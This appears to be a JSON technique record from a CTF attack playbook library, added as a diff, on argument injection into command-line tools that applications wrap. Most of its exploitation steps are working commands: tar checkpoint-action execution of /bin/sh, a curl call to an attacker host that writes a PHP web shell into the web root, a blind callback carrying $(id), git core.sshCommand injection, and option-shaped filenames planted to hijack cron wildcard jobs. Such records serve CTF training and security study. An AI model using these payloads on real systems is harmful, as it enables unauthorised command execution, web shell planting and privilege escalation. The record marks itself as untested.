@@ -1,0 +1,385 @@
+{
+  "schema_version": "2.0",
+  "record_scope": "technique",
+  "search_visibility": "technique",
+  "aliases": [
+    "option injection",
+    "tar checkpoint-action",
+    "CLI argument injection"
+  ],
+  "related_techniques": [
+    "command-injection",
+    "cron-abuse"
+  ],
+  "required_evidence": [
+    {
+      "kind": "artifact",
+      "description": "Request/input and the resulting CLI error or behavior",
+      "required": true,
+      "source": ""
+    },
+    {
+      "kind": "artifact",
+      "description": "Command execution or file write proof",
+      "required": true,
+      "source": ""
+    }
+  ],
+  "prerequisite_checks": [],
+  "tool_details": [],
+  "expected_results": {
+    "success_criteria": [
+      "Injected option accepted",
+      "Command execution or arbitrary file write",
+      "Flag read"
+    ],
+    "artifacts": [
+      "request log",
+      "command output"
+    ],
+    "confidence": "high"
+  },
+  "failure_modes": [
+    {
+      "symptom": "Input is prefixed with -- or sanitized",
+      "likely_cause": "Command uses an end-of-options terminator",
+      "alternative": "Target a different argument position or tool",
+      "next_technique": "command-injection"
+    }
+  ],
+  "difficulty_rationale": "",
+  "estimated_time": {
+    "min_minutes": 10,
+    "max_minutes": 45,
+    "notes": "Depends on how much of the command line is user-controlled."
+  },
+  "secrets_policy": {
+    "scope": "technique",
+    "contains_live_secrets": false,
+    "redaction": "flags,credentials,tokens,private_keys",
+    "challenge_context_ref": ""
+  },
+  "challenge_context": {},
+  "quality_flags": [],
+  "id": "gap-argument-option-injection",
+  "technique_id": "TECH-A858EF06B59C553F",
+  "name": "Argument injection — turn user input into CLI options",
+  "category": "web",
+  "schema_category": "",
+  "subcategory": "command_injection",
+  "platform": "Applications shelling out to CLI tools",
+  "difficulty": "medium",
+  "os": "",
+  "services": [],
+  "technologies": [
+    "Unix CLI",
+    "tar",
+    "curl",
+    "git",
+    "ffmpeg",
+    "cron"
+  ],
+  "description": "When user input reaches a command line but shell metacharacters are filtered, inject additional options instead. Classic targets are tar (--checkpoint-action), curl (--output/--config), git (--upload-pack), ffmpeg, rsync, and zip. Often chained with wildcard/cron abuse.",
+  "concept": "Argument injection does not need a shell: if the application passes user input as an argument, a leading dash becomes an option the underlying tool interprets.",
+  "objective": "Achieve command execution or file write by injecting CLI options into a wrapped command.",
+  "prerequisites": [],
+  "indicators": [
+    "Input passed to tar/curl/git/ffmpeg/rsync/zip",
+    "Shell metacharacters are escaped but spaces/dashes are allowed",
+    "Error messages reveal the wrapped command",
+    "Cron job runs a wildcard command in a writable directory"
+  ],
+  "flag_method": {
+    "method": "Use the injected option to execute a command or write a web shell, then read the flag.",
+    "location": "Web root, cron user's home, or command output.",
+    "format": "PREFIX{placeholder}"
+  },
+  "lessons_learned": [
+    "No shell needed: a leading dash is enough for option injection.",
+    "tar --checkpoint-action is the canonical cron/wildcard escalation.",
+    "Always confirm the exact wrapped command before choosing options."
+  ],
+  "negative_results": [],
+  "source": {
+    "repository": "local",
+    "author": "ctf-hunter session",
+    "retrieved_at": "2026-12-02"
+  },
+  "source_urls": [],
+  "source_repository": "local",
+  "author": "ctf-hunter session",
+  "license": "",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Derived from challenge write-ups in the local corpus; method was not independently re-executed.",
+    "evidence": "Corpus prevalence and command patterns extracted from indexed challenge records.",
+    "method": "",
+    "independent": false,
+    "reproduced_at": "",
+    "evidence_level": "",
+    "reviewer": "",
+    "updated_at": "2026-12-02T08:11:03.788216+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Derived from challenge write-ups in the local corpus; method was not independently re-executed. Corpus prevalence and command patterns extracted from indexed challenge records.",
+  "when": {
+    "signals": [
+      "user-controlled filename or URL",
+      "command output reflects CLI errors",
+      "no shell metacharacters but dashes accepted"
+    ],
+    "services": [],
+    "os": "linux",
+    "not_for": []
+  },
+  "steps": [
+    {
+      "id": "confirm",
+      "order": 1,
+      "phase": "analysis",
+      "title": "Confirm the wrapped command",
+      "action": "Trigger an error and identify which CLI receives the input and where the argument sits.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl -s 'http://{target}/download?file=test' ; curl -s 'http://{target}/download?file=--help'",
+      "commands": [
+        {
+          "shell": "curl -s 'http://{target}/download?file=test' ; curl -s 'http://{target}/download?file=--help'",
+          "description": "",
+          "expected": "Usage/error output from the underlying tool."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Usage/error output from the underlying tool.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use timing or a benign option such as --version to confirm parsing.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "tar",
+      "order": 2,
+      "phase": "exploitation",
+      "title": "Exploit tar checkpoint options",
+      "action": "Inject checkpoint options that execute a command; pair with a wildcard or cron invocation when needed.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "tar -cf /dev/null /dev/null --checkpoint=1 --checkpoint-action=exec=/bin/sh",
+      "commands": [
+        {
+          "shell": "tar -cf /dev/null /dev/null --checkpoint=1 --checkpoint-action=exec=/bin/sh",
+          "description": "",
+          "expected": "Shell or command execution as the tar user."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Shell or command execution as the tar user.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use --checkpoint-action=exec='curl http://{lhost}/$(id)' for blind confirmation.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "curl-git",
+      "order": 3,
+      "phase": "exploitation",
+      "title": "Try curl/git/ffmpeg options",
+      "action": "Use options that write files or execute helpers when the input is passed to these tools.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl --output /var/www/html/shell.php http://{lhost}/payload; git -c core.sshCommand='id' clone {repo}; ffmpeg -f lavfi -i nullsrc -f null -",
+      "commands": [
+        {
+          "shell": "curl --output /var/www/html/shell.php http://{lhost}/payload; git -c core.sshCommand='id' clone {repo}; ffmpeg -f lavfi -i nullsrc -f null -",
+          "description": "",
+          "expected": "File write or command execution."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "File write or command execution.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Check rsync --rsh, zip --unzip-command, or find -exec style wrappers.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "cron",
+      "order": 4,
+      "phase": "exploitation",
+      "title": "Chain with wildcard or cron abuse",
+      "action": "If a scheduled job runs tar/rsync in a writable directory, place option-shaped filenames.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "touch -- '--checkpoint=1' '--checkpoint-action=exec=sh shell.sh'; ls -la",
+      "commands": [
+        {
+          "shell": "touch -- '--checkpoint=1' '--checkpoint-action=exec=sh shell.sh'; ls -la",
+          "description": "",
+          "expected": "Scheduled command executes the payload."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Scheduled command executes the payload.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Watch process execution with pspy to learn the exact command line.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "confirm",
+      "order": 1,
+      "phase": "analysis",
+      "title": "Confirm the wrapped command",
+      "action": "Trigger an error and identify which CLI receives the input and where the argument sits.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl -s 'http://{target}/download?file=test' ; curl -s 'http://{target}/download?file=--help'",
+      "commands": [
+        {
+          "shell": "curl -s 'http://{target}/download?file=test' ; curl -s 'http://{target}/download?file=--help'",
+          "description": "",
+          "expected": "Usage/error output from the underlying tool."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Usage/error output from the underlying tool.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use timing or a benign option such as --version to confirm parsing.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "tar",
+      "order": 2,
+      "phase": "exploitation",
+      "title": "Exploit tar checkpoint options",
+      "action": "Inject checkpoint options that execute a command; pair with a wildcard or cron invocation when needed.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "tar -cf /dev/null /dev/null --checkpoint=1 --checkpoint-action=exec=/bin/sh",
+      "commands": [
+        {
+          "shell": "tar -cf /dev/null /dev/null --checkpoint=1 --checkpoint-action=exec=/bin/sh",
+          "description": "",
+          "expected": "Shell or command execution as the tar user."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Shell or command execution as the tar user.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use --checkpoint-action=exec='curl http://{lhost}/$(id)' for blind confirmation.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "curl-git",
+      "order": 3,
+      "phase": "exploitation",
+      "title": "Try curl/git/ffmpeg options",
+      "action": "Use options that write files or execute helpers when the input is passed to these tools.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl --output /var/www/html/shell.php http://{lhost}/payload; git -c core.sshCommand='id' clone {repo}; ffmpeg -f lavfi -i nullsrc -f null -",
+      "commands": [
+        {
+          "shell": "curl --output /var/www/html/shell.php http://{lhost}/payload; git -c core.sshCommand='id' clone {repo}; ffmpeg -f lavfi -i nullsrc -f null -",
+          "description": "",
+          "expected": "File write or command execution."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "File write or command execution.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Check rsync --rsh, zip --unzip-command, or find -exec style wrappers.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "cron",
+      "order": 4,
+      "phase": "exploitation",
+      "title": "Chain with wildcard or cron abuse",
+      "action": "If a scheduled job runs tar/rsync in a writable directory, place option-shaped filenames.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "touch -- '--checkpoint=1' '--checkpoint-action=exec=sh shell.sh'; ls -la",
+      "commands": [
+        {
+          "shell": "touch -- '--checkpoint=1' '--checkpoint-action=exec=sh shell.sh'; ls -la",
+          "description": "",
+          "expected": "Scheduled command executes the payload."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Scheduled command executes the payload.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Watch process execution with pspy to learn the exact command line.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "curl",
+    "tar",
+    "git",
+    "pspy",
+    "bash"
+  ],
+  "playbook_type": "technique",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-12-02T08:11:03.788480+00:00",
+  "updated_at": "2026-12-02T08:11:03.788486+00:00"
+}
